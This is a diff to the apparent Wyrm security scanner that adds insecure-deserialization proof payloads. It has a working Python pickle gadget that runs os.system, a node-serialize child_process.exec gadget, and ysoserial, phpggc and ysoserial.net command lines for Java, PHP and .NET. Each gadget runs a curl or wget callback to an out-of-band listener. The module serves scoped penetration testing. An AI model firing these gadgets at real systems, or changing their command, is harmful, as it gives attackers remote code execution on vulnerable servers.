@@ -63,3 +63,94 @@ def detect_serialized(value) -> dict | None:
         if hit:
             return {"format": hit[0], "desc": hit[1], "encoded": "base64"}
     return None
+
+
+# --------------------------------------------------------------------------------------------------
+# Step 2: a BENIGN, OOB-confirmed proof of impact.
+#
+# A deserialization finding is only real when the sink actually runs attacker-controlled code. Wyrm proves
+# that non-destructively: the gadget's command is a single HTTP GET to Wyrm's own OOB listener (a unique
+# token URL). A hit on that URL means the blob was deserialized and our code ran — remote code execution —
+# while the payload reads nothing, writes nothing and deletes nothing on the target. Scope-gated and opt-in
+# in the panel; this module only builds the bytes and reads the verdict (never deserializes/executes).
+# --------------------------------------------------------------------------------------------------
+
+#: Formats Wyrm can craft a working proof gadget for itself (the rest need an external gadget tool).
+NATIVE_FORMATS = ("python_pickle", "nodejs")
+
+#: External gadget-chain tool per platform: (tool name, a generator command line with {cmd} substituted).
+#: Wyrm can't bundle these gadget classes (they're language runtimes / large payload DBs), so it hands you
+#: the exact command to produce the blob, with the benign OOB command already filled in.
+GADGET_TOOLS = {
+    "java":         ("ysoserial", 'java -jar ysoserial.jar CommonsCollections6 "{cmd}" | base64 -w0'),
+    "php":          ("phpggc", 'phpggc -b Monolog/RCE1 system "{cmd}"'),
+    "dotnet":       ("ysoserial.net", 'ysoserial.exe -f BinaryFormatter -g TypeConfuseDelegate -c "{cmd}" -o base64'),
+    "ruby_marshal": ("Universal Ruby gadget", '# Universal Deserialisation Gadget — set the command to: {cmd}'),
+}
+
+
+def oob_command(url: str) -> str:
+    """A benign proof command: fetch the OOB `url` so a single callback confirms code execution. It makes one
+    HTTP GET and nothing else — no file read/write, no shell beyond the fetch. `curl` with a `wget` fallback
+    covers most Unix targets."""
+    u = (url or "").replace("'", "").replace('"', "").replace("`", "").strip()
+    return f"curl -s {u} || wget -qO- {u}"
+
+
+def python_pickle_payload(cmd: str, b64: bool = True):
+    """A Python pickle whose ``__reduce__`` runs `cmd` via ``os.system`` when the blob is unpickled. Building it
+    does NOT execute anything (``pickle.dumps`` only serializes the reduce tuple). base64 is what goes on the
+    wire; pass ``b64=False`` for the raw bytes."""
+    import os
+    import pickle
+
+    class _R:
+        def __reduce__(self):
+            return (os.system, (cmd,))
+
+    data = pickle.dumps(_R())
+    return base64.b64encode(data).decode() if b64 else data
+
+
+def node_serialize_payload(cmd: str) -> str:
+    """A node-serialize payload: an immediately-invoked function (`_$$ND_FUNC$$_`) that runs `cmd` via
+    child_process.exec the moment the object is unserialize()d."""
+    esc = cmd.replace("\\", "\\\\").replace("'", "\\'")
+    return ('{"wyrm":"_$$ND_FUNC$$_function(){require(\'child_process\').exec(\''
+            + esc + '\')}()"}')
+
+
+def proof_payload(fmt: str, oob_url: str) -> dict:
+    """Build a benign, OOB-confirmed deserialization proof for `fmt`, with the gadget's command set to fetch
+    `oob_url`. Returns a dict:
+
+      - always: ``format``, ``cmd`` (the benign command), ``note``
+      - native formats (``ready=True``): ``blob`` (send-ready), ``encoded`` ('base64' | 'raw')
+      - external formats (``ready=False``): ``tool`` + ``generator`` (the command line to make the blob)
+    """
+    cmd = oob_command(oob_url)
+    if fmt == "python_pickle":
+        return {"format": fmt, "cmd": cmd, "ready": True, "encoded": "base64",
+                "blob": python_pickle_payload(cmd),
+                "note": "Python pickle gadget — os.system via __reduce__ (targets a POSIX host)."}
+    if fmt == "nodejs":
+        return {"format": fmt, "cmd": cmd, "ready": True, "encoded": "raw",
+                "blob": node_serialize_payload(cmd),
+                "note": "node-serialize function gadget — runs on unserialize()."}
+    tool, gen = GADGET_TOOLS.get(fmt, (None, None))
+    if tool:
+        return {"format": fmt, "cmd": cmd, "ready": False, "tool": tool, "generator": gen.format(cmd=cmd),
+                "note": (f"Wyrm can't craft a {fmt} gadget chain itself — run {tool} with the command above to "
+                         "produce the blob, paste it back, then send. The gadget family must match a library on "
+                         "the target.")}
+    return {"format": fmt, "cmd": cmd, "ready": False, "tool": None, "generator": None,
+            "note": "Unrecognised format — detect the blob first."}
+
+
+def verdict(oob_hit: bool) -> dict:
+    """The proof is confirmed only when Wyrm's OOB listener saw the callback token."""
+    return {"confirmed": bool(oob_hit),
+            "detail": ("Callback received — the serialized blob was deserialized and our command ran: remote "
+                       "code execution confirmed." if oob_hit else
+                       "No callback yet. The sink may not deserialize this input, the gadget family may not "
+                       "match the target's libraries, or the target can't reach your OOB listener.")}
